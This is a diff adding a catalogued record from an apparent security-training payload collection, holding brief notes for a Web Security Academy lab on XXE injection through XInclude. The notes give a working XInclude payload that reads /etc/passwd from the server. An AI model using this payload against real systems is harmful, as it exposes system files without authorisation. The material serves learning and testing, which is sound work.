@@ -1,0 +1,25 @@
+id: wsa/xxe-injection/lab-07/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-07/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-07/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 9cbc48a4c173b81ca18a1d8e3c27c6c7e4be81910298c6d0f4c5ab8a9342b762
+ingest_hash: f268ffb63f9c4cb14d78403dbc6ba57ebcfbb40198eefeea319930c1637ca757
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab 7 - Exploiting XInclude to retrieve files
+
+  Target Goal - Exploit XXE injection to retrieve the content of the /etc/passwd
+
+  Analysis:
+
+  <foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
